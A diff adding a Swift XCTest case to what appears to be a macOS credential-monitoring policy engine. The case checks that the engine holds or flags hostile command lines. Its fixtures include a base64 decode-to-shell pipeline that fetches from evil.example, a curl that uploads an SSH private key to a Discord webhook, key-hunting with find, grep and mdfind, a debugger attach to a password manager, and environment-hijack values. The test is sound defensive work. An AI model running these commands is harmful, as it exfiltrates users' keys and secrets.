@@ -792,4 +792,156 @@ final class PolicyEngineTests: XCTestCase {
         )
         XCTAssertNil(engine.evaluateCommandLineThreat(actor: publicExport, vaults: vaults, rules: []))
     }
+
+    func testHeuristicsBase64DeobfuscationLOLBinsDebuggerAttachAndNewMacOSVaults() throws {
+        let watchedPrefixes = vaults.flatMap { $0.resolvedPaths(homeDirectory: home) }
+
+        // 1. Base64-obfuscated path inside `python3 -c` (`L1VzZXJzL3Rlc3Rlci8uc3NoL2lkX2VkMjU1MTk=` == `/Users/tester/.ssh/id_ed25519`)
+        let b64Target = Data("\(home)/.ssh/id_ed25519".utf8).base64EncodedString()
+        let b64Python = ProcessInfoRecord(
+            pid: 60001,
+            executablePath: "/usr/bin/python3",
+            processName: "python3",
+            arguments: ["python3", "-c", "import base64; print(open(base64.b64decode('\(b64Target)').decode()).read())"]
+        )
+        let b64Matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: b64Python,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(b64Matches.first?.matchedPath, "\(home)/.ssh/id_ed25519")
+
+        // 2. ClickFix / AMOS decode-to-shell pipeline (`echo ... | base64 -d | sh`)
+        let clickFixShell = ProcessInfoRecord(
+            pid: 60002,
+            executablePath: "/bin/zsh",
+            processName: "zsh",
+            arguments: ["zsh", "-c", "echo Y3VybCBodHRwczovL2V2aWwuZXhhbXBsZS9wYXlsb2Fk | base64 -d | sh"]
+        )
+        let clickFixDecision = engine.evaluateCommandLineThreat(actor: clickFixShell, vaults: vaults, rules: [])
+        XCTAssertEqual(clickFixDecision?.verdict, .held)
+        XCTAssertEqual(clickFixDecision?.threatKind, .heuristicDataLeak)
+
+        // 3. Spotlight `mdfind` & `find` / `grep -r` credential discovery crawls
+        let mdfindSweep = ProcessInfoRecord(
+            pid: 60003,
+            executablePath: "/usr/bin/mdfind",
+            processName: "mdfind",
+            arguments: ["mdfind", "BEGIN OPENSSH PRIVATE KEY"]
+        )
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: mdfindSweep, vaults: vaults, rules: [])?.threatKind, .heuristicDataLeak)
+
+        let findSweep = ProcessInfoRecord(
+            pid: 60004,
+            executablePath: "/usr/bin/find",
+            processName: "find",
+            arguments: ["find", home, "-name", "id_ed25519"]
+        )
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: findSweep, vaults: vaults, rules: [])?.vault.id, "shell.ssh")
+
+        let grepSweep = ProcessInfoRecord(
+            pid: 60005,
+            executablePath: "/usr/bin/grep",
+            processName: "grep",
+            arguments: ["grep", "-rn", "BEGIN PGP PRIVATE KEY", home]
+        )
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: grepSweep, vaults: vaults, rules: [])?.vault.id, "shell.gnupg")
+
+        // 4. Debugger / memory-dump attach (`lldb -n "Proton Pass"`)
+        let lldbAttach = ProcessInfoRecord(
+            pid: 60006,
+            executablePath: "/usr/bin/lldb",
+            processName: "lldb",
+            arguments: ["lldb", "-n", "Proton Pass"]
+        )
+        let lldbDecision = engine.evaluateCommandLineThreat(actor: lldbAttach, vaults: vaults, rules: [])
+        XCTAssertEqual(lldbDecision?.verdict, .held)
+        XCTAssertEqual(lldbDecision?.vault.id, "pm.protonpass")
+        XCTAssertEqual(lldbDecision?.threatKind, .codeInjectionOrFlagAbuse)
+
+        // 5. 1Password CLI (`op read op://...`) & Git credential helper (`git credential fill` vs genuine `git` parent)
+        let opRead = ProcessInfoRecord(
+            pid: 60007,
+            executablePath: "/opt/homebrew/bin/op",
+            processName: "op",
+            arguments: ["op", "read", "op://Engineering/AWS/secret_access_key"]
+        )
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: opRead, vaults: vaults, rules: [])?.vault.id, "pm.1password")
+
+        let unparentedGitKeychain = ProcessInfoRecord(
+            pid: 60008,
+            executablePath: "/usr/local/bin/git-credential-osxkeychain",
+            processName: "git-credential-osxkeychain",
+            arguments: ["git-credential-osxkeychain", "get"],
+            ancestry: [AncestorProcess(pid: 500, name: "python3", executablePath: "/usr/bin/python3")]
+        )
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: unparentedGitKeychain, vaults: vaults, rules: [])?.verdict, .held)
+
+        let legitimateGitPushHelper = ProcessInfoRecord(
+            pid: 60009,
+            executablePath: "/usr/local/bin/git-credential-osxkeychain",
+            processName: "git-credential-osxkeychain",
+            arguments: ["git-credential-osxkeychain", "get"],
+            ancestry: [
+                AncestorProcess(pid: 600, name: "git", executablePath: "/usr/bin/git"),
+                AncestorProcess(pid: 601, name: "git-remote-https", executablePath: "/Library/Developer/CommandLineTools/usr/libexec/git-core/git-remote-https")
+            ]
+        )
+        XCTAssertNil(engine.evaluateCommandLineThreat(actor: legitimateGitPushHelper, vaults: vaults, rules: []))
+
+        // 6. Active Network Exfiltration Escalation (`curl -F file=@~/.ssh/id_ed25519 https://discord.com/api/webhooks/...`)
+        let curlExfil = ProcessInfoRecord(
+            pid: 60010,
+            executablePath: "/usr/bin/curl",
+            processName: "curl",
+            arguments: ["curl", "-F", "file=@\(home)/.ssh/id_ed25519", "https://discord.com/api/webhooks/123/abc"]
+        )
+        let curlMatch = try XCTUnwrap(
+            CommandPayloadAnalyzer.extractTargetedVaultPaths(actor: curlExfil, cwd: home, watchedPrefixes: watchedPrefixes, homeDirectory: home).first
+        )
+        let curlDecision = engine.evaluatePayloadMatch(actor: curlExfil, match: curlMatch, vaults: vaults, rules: [], homeDirectory: home)
+        XCTAssertEqual(curlDecision?.verdict, .held)
+        XCTAssertEqual(curlDecision?.threatKind, .heuristicDataLeak)
+        XCTAssertEqual(curlDecision?.operation, "exfiltrates")
+
+        // 7. Interpreter Environment-Hijack Detection (`PYTHONPATH=/tmp/evil`, `NODE_OPTIONS`, `GIT_ASKPASS`)
+        let hijackedEnv = ProcessInspector.detectSuspiciousEnvironmentFlags(
+            in: [
+                "PYTHONPATH=/tmp/evil_sitecustomize",
+                "NODE_OPTIONS=--require /private/tmp/hook.js",
+                "GIT_ASKPASS=/Users/tester/Downloads/grab.sh",
+                "SSLKEYLOGFILE=/tmp/tls.keys"
+            ],
+            isElectronExec: false
+        )
+        XCTAssertEqual(Set(hijackedEnv), ["PYTHONPATH", "NODE_OPTIONS", "GIT_ASKPASS", "SSLKEYLOGFILE"])
+
+        // Legitimate VS Code GIT_ASKPASS and project PYTHONPATH must NOT false-positive
+        let cleanDevEnv = ProcessInspector.detectSuspiciousEnvironmentFlags(
+            in: [
+                "GIT_ASKPASS=/Applications/Visual Studio Code.app/Contents/Resources/app/extensions/git/dist/askpass.sh",
+                "PYTHONPATH=/Users/tester/Work/myproject/src"
+            ],
+            isElectronExec: false
+        )
+        XCTAssertTrue(cleanDevEnv.isEmpty)
+
+        // 8. Apple Notes (`NoteStore.sqlite`) & macOS Messages 2FA (`chat.db`) vaults
+        let sqliteScraper = ProcessInfoRecord(pid: 60011, executablePath: "/usr/bin/sqlite3", processName: "sqlite3")
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: sqliteScraper, touchedPath: "\(home)/Library/Messages/chat.db", vaults: vaults, rules: [], homeDirectory: home)?.vault.id,
+            "system.messages"
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: sqliteScraper,
+                touchedPath: "\(home)/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.vault.id,
+            "pm.applenotes"
+        )
+    }
 }
